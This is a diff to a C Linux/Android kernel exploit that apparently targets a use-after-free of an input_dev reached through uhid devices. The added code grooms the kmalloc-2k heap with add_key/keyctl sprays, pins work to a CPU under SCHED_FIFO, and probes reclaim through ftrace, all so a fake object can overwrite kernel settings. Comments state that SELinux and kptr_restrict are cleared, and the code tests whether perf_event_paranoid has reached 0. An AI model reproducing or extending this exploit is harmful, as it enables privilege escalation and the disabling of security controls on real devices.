@@ -82,11 +82,22 @@ static int pin_reclaim(cpu_set_t *saved)
     if (sched_getaffinity(0, sizeof(*saved), saved) != 0)
         return -1;
     if (g_reclaim_cpu < 0)
-        g_reclaim_cpu = g_oncpu[0];
+        g_reclaim_cpu = g_oncpu[g_nonline - 1];
     CPU_ZERO(&one);
     CPU_SET(g_reclaim_cpu, &one);
     if (sched_setaffinity(0, sizeof(one), &one) != 0)
         return -1;
+    /* Stay on that CPU across the free and the add_key. FIFO is optional. */
+    {
+        struct sched_param sp;
+
+        memset(&sp, 0, sizeof(sp));
+        sp.sched_priority = 1;
+        if (sched_setscheduler(0, SCHED_FIFO, &sp) == 0)
+            printf("[ch] reclaim sched fifo cpu %d\n", g_reclaim_cpu);
+        else
+            printf("[ch] reclaim sched fifo unavailable errno=%d\n", errno);
+    }
     return 0;
 }
 
@@ -392,6 +403,197 @@ static void nl_fire(int cpu, long count, const unsigned char *buf)
     }
 }
 
+/* add_key copies the user buffer with kvmalloc(datalen) and then
+ * user_preparse does kmalloc(24+datalen), both GFP_KERNEL kmalloc-2k when
+ * datalen is 1520. The copy is freed before the syscall returns, so it
+ * only bounces the freshest object. The payload is the second alloc and
+ * is what we keep. Unix skbs are GFP_KERNEL_ACCOUNT. This shell cannot
+ * create NETLINK_USERSOCK. 8-core phones never call this.
+ *
+ * After the touch input_dev is freed it is the freelist head. One sacrificial
+ * add_key bounces it and holds some other object. Revoking that pushes the
+ * other object in front, and the next payload alloc is the input_dev. */
+#ifndef __NR_add_key
+#define __NR_add_key 217
+#endif
+#ifndef __NR_keyctl
+#define __NR_keyctl 219
+#endif
+#define KEYCTL_REVOKE 3
+#define KEY_HDR 24
+#define KEY_PAYLEN 1520
+
+static int key_serial;
+static int key_warned;
+static int key_hold;
+static int key_anchor = -1;
+static int key_ring = -3; /* KEY_SPEC_SESSION_KEYRING */
+static int key_ring_errno;
+static int key_ready;
+static int key_retarget_logged;
+
+static void key_wait_rcu(void)
+{
+    long end = now_ms() + 50;
+
+    /* Stay on this CPU until the payload's RCU callback has run. */
+    while (now_ms() < end)
+        __asm__ __volatile__("" ::: "memory");
+}
+
+static void key_fill(unsigned char *payload, const unsigned char *unix_buf)
+{
+    memset(payload, 0, KEY_PAYLEN);
+    memcpy(payload + (DEV_EVBIT - KEY_HDR), unix_buf + DEV_EVBIT, 8);
+    memcpy(payload + (DEV_SWBIT - KEY_HDR), unix_buf + DEV_SWBIT, 8);
+    memcpy(payload + (DEV_SWSTATE - KEY_HDR), unix_buf + DEV_SWSTATE, 8);
+    memcpy(payload + (DEV_NUM - KEY_HDR), unix_buf + DEV_NUM, 4);
+    memcpy(payload + (DEV_MAX - KEY_HDR), unix_buf + DEV_MAX, 4);
+    memcpy(payload + (DEV_VALS - KEY_HDR), unix_buf + DEV_VALS, 8);
+}
+
+static long key_once(const void *data, size_t len)
+{
+    char name[32];
+
+    snprintf(name, sizeof(name), "u%d", key_serial++);
+    errno = 0;
+    return syscall(__NR_add_key, "user", name, data, len, key_ring);
+}
+
+static void key_revoke_id(int id)
+{
+    if (id >= 0)
+        syscall(__NR_keyctl, KEYCTL_REVOKE, id);
+}
+
+/* Find a keyring with a tiny key so the real spray does not retry. A
+ * 1-byte payload is not kmalloc-2k. */
+static void key_prepare(void)
+{
+    static const int rings[] = { -3, -4, -2, -1, -5 };
+    char byte = 0;
+
+    if (g_nonline <= 8 || key_ready)
+        return;
+    key_ready = 1;
+    key_ring_errno = EACCES;
+    for (int r = 0; r < 5; r++) {
+        long id;
+
+        key_ring = rings[r];
+        id = key_once(&byte, 1);
+        if (id >= 0) {
+            key_ring_errno = 0;
+            key_revoke_id((int)id);
+            printf("[ch] key ring=%d\n", key_ring);
+            return;
+        }
+        key_ring_errno = errno ? errno : EACCES;
+    }
+    printf("[ch] key ring unavailable errno=%d\n", key_ring_errno);
+}
+
+static void key_drop(void)
+{
+    int id;
+
+    if (key_hold)
+        return;
+    id = key_anchor;
+    key_anchor = -1;
+    if (id < 0)
+        return;
+    key_revoke_id(id);
+    /* Payload is freed from RCU. It must not still be the freelist head
+     * when the next touch input_dev is freed. No anchor on the 8-core path. */
+    key_wait_rcu();
+}
+
+/* HEAD is the freed input_dev. Bounce it, free a different kmalloc-2k in
+ * front of it, then hold it with the second payload. */
+static int key_capture(const unsigned char *unix_buf)
+{
+    static unsigned char scratch[KEY_PAYLEN];
+    static unsigned char payload[KEY_PAYLEN];
+    long waste = -1, id = -1;
+    int err = 0;
+
+    if (key_ring_errno)
+        err = key_ring_errno;
+    else {
+        memset(scratch, 0, sizeof(scratch));
+        waste = key_once(scratch, KEY_PAYLEN);
+        if (waste < 0)
+            err = errno;
+        else {
+            key_revoke_id((int)waste);
+            key_wait_rcu();
+            key_fill(payload, unix_buf);
+            id = key_once(payload, KEY_PAYLEN);
+            if (id < 0)
+                err = errno;
+            else
+                key_anchor = (int)id;
+        }
+    }
+    if (!key_warned) {
+        printf("[ch] key spray planted=%d budget=1 maxbytes=0 ring=%d errno=%d anchor=%d\n",
+               key_anchor >= 0, key_ring, err, key_anchor);
+        key_warned = 1;
+        /* Stop before the unix flood overwrites the kfree/reuse records. */
+        wr(TR "/tracing_on", "0");
+    }
+    return key_anchor >= 0 ? 0 : -1;
+}
+
+/* Anchor currently holds the dangling input_dev. Put a fresh payload there. */
+static int key_retarget(const unsigned char *unix_buf)
+{
+    static unsigned char scratch[KEY_PAYLEN];
+    static unsigned char payload[KEY_PAYLEN];
+    int old = key_anchor;
+    long waste = -1, id = -1;
+    int err = 0;
+
+    key_anchor = -1;
+    key_revoke_id(old);
+    key_wait_rcu();
+    memset(scratch, 0, sizeof(scratch));
+    waste = key_once(scratch, KEY_PAYLEN);
+    if (waste < 0) {
+        err = errno;
+        goto out;
+    }
+    key_revoke_id((int)waste);
+    key_wait_rcu();
+    key_fill(payload, unix_buf);
+    id = key_once(payload, KEY_PAYLEN);
+    if (id < 0) {
+        err = errno;
+        goto out;
+    }
+    key_anchor = (int)id;
+out:
+    if (!key_retarget_logged || key_anchor < 0) {
+        printf("[ch] key retarget anchor=%d errno=%d\n", key_anchor, err);
+        key_retarget_logged = 1;
+    }
+    return key_anchor >= 0 ? 0 : -1;
+}
+
+static void key_plant(const unsigned char *unix_buf)
+{
+    if (g_nonline <= 8)
+        return;
+    if ((int)DEV_EVBIT < KEY_HDR || (int)DEV_VALS + 8 > KEY_HDR + KEY_PAYLEN)
+        return;
+    if (key_hold && key_anchor >= 0) {
+        key_retarget(unix_buf);
+        return;
+    }
+}
+
 static int spray_setup(void)
 {
     int rcv = 1048576;
@@ -414,6 +616,9 @@ static void spray_drain(void)
 {
     static unsigned char tmp[65536];
 
+    /* Drop the previous GFP_KERNEL payloads before the next plant.
+     * No keys yet on the 8-core path, so this does not sleep there. */
+    key_drop();
     for (int p = 0; p < SPRAY_PAIRS; p++) {
         if (spray_fd[p][1] < 0)
             continue;
@@ -507,6 +712,9 @@ static int spray_spread(long n, long ms, const unsigned char *buf)
     long chunks = (n + chunk - 1) / chunk;
     long gap_us = chunks > 1 ? ms * 1000 / (chunks - 1) : 0;
 
+    /* Before the unix writes, so a just-freed input_dev is still the
+     * first GFP_KERNEL slot. No-op on 8-core phones. */
+    key_plant(buf);
     if (gap_us < 1000)
         gap_us = 1000;
     for (long c = 0; c < chunks; c++) {
@@ -770,9 +978,11 @@ static int g_ftN;
 struct reclaim_probe {
     int freed;
     int hit;
+    int devs;
     unsigned long long req;
     unsigned long long alloc;
     unsigned long long site;
+    unsigned long long last;
     int kmalloc_recs;
     int kfree_recs;
 };
@@ -784,7 +994,11 @@ static void reclaim_probe_cb(const unsigned char *p, size_t total, void *ctx)
 
     if (total >= 40) {
         c->kmalloc_recs++;
-        if (g_ftA && ptr == g_ftA) {
+        if (u64(p, 24) == 1592 && u64(p, 32) == 2048 &&
+            (ptr >> 48) == 0xffffULL) {
+            c->last = ptr;
+            c->devs++;
+        } else if (c->last && ptr == c->last) {
             c->hit++;
             c->req = u64(p, 24);
             c->alloc = u64(p, 32);
@@ -792,7 +1006,7 @@ static void reclaim_probe_cb(const unsigned char *p, size_t total, void *ctx)
         }
     } else {
         c->kfree_recs++;
-        if (g_ftA && ptr == g_ftA)
+        if (c->last && ptr == c->last)
             c->freed++;
     }
 }
@@ -1309,6 +1523,49 @@ static void capcheck(void)
  * addresses for this boot. */
 unsigned long long g_slide;
 
+/* Pad first, touch second, so the touch input_dev is the newest
+ * kmalloc-2k on this CPU. The caller destroys the touch immediately. */
+static int fresh_pair(int *pad, int *touch, int round)
+{
+    char pn[16], tn[16], pp[24], tp[24];
+    int np = -1, nt = -1, pad_ok = 0, touch_ok = 0;
+
+    snprintf(pn, sizeof(pn), "ch-padL%d", round);
+    snprintf(tn, sizeof(tn), "ch-touchL%d", round);
+    snprintf(pp, sizeof(pp), "pL%d/pad", round);
+    snprintf(tp, sizeof(tp), "pL%d/touch", round);
+    np = uhid_open();
+    nt = uhid_open();
+    if (np < 0 || nt < 0)
+        goto fail;
+    if (uhid_create(np, pn, pp, 0x1102, rdesc_pad, sizeof(rdesc_pad)) != 0 ||
+        !pump_until_start(np, now_ms() + 2000))
+        goto fail;
+    pad_ok = 1;
+    /* Keep the trace window to this touch alloc, its free, and the key spray. */
+    if (!key_warned) {
+        trace_clear();
+        wr(TR "/tracing_on", "1");
+    }
+    if (uhid_create(nt, tn, tp, 0x1101, rdesc_touch, sizeof(rdesc_touch)) != 0 ||
+        !pump_until_start(nt, now_ms() + 2000))
+        goto fail;
+    touch_ok = 1;
+    *pad = np;
+    *touch = nt;
+    return 0;
+fail:
+    if (touch_ok)
+        uhid_destroy(nt);
+    if (pad_ok)
+        uhid_destroy(np);
+    if (nt >= 0)
+        close(nt);
+    if (np >= 0)
+        close(np);
+    return -1;
+}
+
 static int exploit_main(int argc, char **argv)
 {
     unsigned char *buf;
@@ -1444,46 +1701,90 @@ static int exploit_main(int argc, char **argv)
 
     /* Pre-window: destroy the touch and prime the slot with a control
      * store.  The fake is primed so the following pad report lands in the
-     * freed input_dev slot; SELinux and kptr_restrict are cleared next. */
+     * freed input_dev slot; SELinux and kptr_restrict are cleared next.
+     * More than 8 cpus: allocate a new touch last and free it immediately
+     * so the next GFP_KERNEL kmalloc (add_key) is the one that reclaims it.
+     * The 8-core path still destroys the original touch and uses unix only. */
     printf("[ch] pre-window: destroy + control store\n");
-    if (nl_ready) {
-        trace_clear();
-        wr(TR "/tracing_on", "1");
-    }
-    uhid_destroy(ft);
-    close(ft);
-    ft = -1;
-    {
+    if (g_nonline <= 8) {
+        uhid_destroy(ft);
+        close(ft);
+        ft = -1;
+        {
+            int hit = 0;
+
+            for (int r = 0; r < 8 && !hit; r++) {
+                spray_drain();
+                build_zero(buf, ctl, value);
+                spray_spread(2048, 40, buf);
+                uhid_input_raw(fp, rep, sizeof(rep));
+                usleep(30000);
+                if (read_int_file("/proc/sys/kernel/perf_event_paranoid") == 0)
+                    hit = 1;
+                printf("[ch] pre ctl round %d -> %d\n", r,
+                       read_int_file("/proc/sys/kernel/perf_event_paranoid"));
+            }
+            if (!hit) {
+                puts("[ch] pre control store failed");
+                return 1;
+            }
+        }
+    } else {
         int hit = 0;
 
+        key_prepare();
+        trace_clear();
+        wr(TR "/tracing_on", "1");
         for (int r = 0; r < 8 && !hit; r++) {
+            int pad = fp, touch = -1;
+
+            if (fresh_pair(&pad, &touch, r) != 0) {
+                printf("[ch] fresh pair failed errno=%d\n", errno);
+                pad = fp;
+                if (ft >= 0) {
+                    touch = ft;
+                    ft = -1;
+                }
+            }
             spray_drain();
             build_zero(buf, ctl, value);
+            if (touch >= 0) {
+                uhid_destroy(touch);
+                /* Next kmalloc-2k must be the sacrificial add_key. */
+                key_capture(buf);
+                close(touch);
+            }
             spray_spread(2048, 40, buf);
-            uhid_input_raw(fp, rep, sizeof(rep));
+            uhid_input_raw(pad, rep, sizeof(rep));
             usleep(30000);
             if (read_int_file("/proc/sys/kernel/perf_event_paranoid") == 0)
                 hit = 1;
             printf("[ch] pre ctl round %d -> %d\n", r,
                    read_int_file("/proc/sys/kernel/perf_event_paranoid"));
-            if (r == 0 && nl_ready) {
+            if (r == 0) {
                 struct reclaim_probe rp;
                 unsigned char *rawk = malloc(BUF_BYTES);
+                int cpu = g_reclaim_cpu >= 0 ? g_reclaim_cpu : g_oncpu[0];
 
                 wr(TR "/tracing_on", "0");
                 memset(&rp, 0, sizeof(rp));
                 if (rawk) {
-                    for (int ck = 0; ck < g_nonline; ck++) {
-                        long nk = read_cpu(g_oncpu[ck], rawk, BUF_BYTES);
+                    long nk = read_cpu(cpu, rawk, BUF_BYTES);
 
-                        if (nk > 0)
-                            trace_scan_min(rawk, nk, 24, reclaim_probe_cb, &rp);
-                    }
+                    if (nk > 0)
+                        trace_scan_min(rawk, nk, 24, reclaim_probe_cb, &rp);
                     free(rawk);
                 }
-                printf("[ch] reclaim touch_kfree=%d touch_reuse=%d req=%llu alloc=%llu site=%#llx recs=%d/%d\n",
-                       rp.freed, rp.hit, rp.req, rp.alloc, rp.site,
-                       rp.kfree_recs, rp.kmalloc_recs);
+                printf("[ch] reclaim devs=%d kfree=%d reuse=%d req=%llu alloc=%llu ptr=%#llx site=%#llx recs=%d/%d\n",
+                       rp.devs, rp.freed, rp.hit, rp.req, rp.alloc, rp.last,
+                       rp.site, rp.kfree_recs, rp.kmalloc_recs);
+            }
+            if (hit) {
+                fp = pad;
+                key_hold = 1;
+            } else if (pad != fp) {
+                uhid_destroy(pad);
+                close(pad);
             }
         }
         if (!hit) {
